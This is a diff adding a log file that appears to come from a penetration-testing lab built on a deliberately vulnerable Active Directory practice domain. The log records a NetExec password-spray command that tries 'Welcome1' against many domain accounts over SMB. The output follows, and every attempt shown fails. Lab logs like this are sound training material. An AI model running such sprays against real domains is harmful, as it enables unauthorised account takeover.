@@ -1,0 +1,26 @@
+# 2026-06-27T05:56:33-10:00
+# phase: 4.2_initial-access
+# tag:   08_spray-welcome1
+# command: nxc smb 192.168.56.10 -u /home/kali/Desktop/GOAD-DOC/4.2_initial-access/_wordlists/users_all.txt -p Welcome1 -d sevenkingdoms.local --continue-on-success
+---
+SMB                      192.168.56.10   445    KINGSLANDING     [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING) (domain:sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\joffrey.baratheon:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\robert.baratheon:Welcome1 STATUS_ACCOUNT_RESTRICTION
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\jaime.lannister:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\cersei.lannister:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\tywin.lannister:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\stannis.baratheon:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\eddard.stark:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\catelyn.stark:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\robb.stark:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\sansa.stark:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\arya.stark:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\brandon.stark:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\jon.snow:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\samwell.tarly:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\hodor:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\sql_svc:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\daenerys.targaryen:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\viserys.targaryen:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\jorah.mormont:Welcome1 STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\khal.drogo:Welcome1 STATUS_LOGON_FAILURE
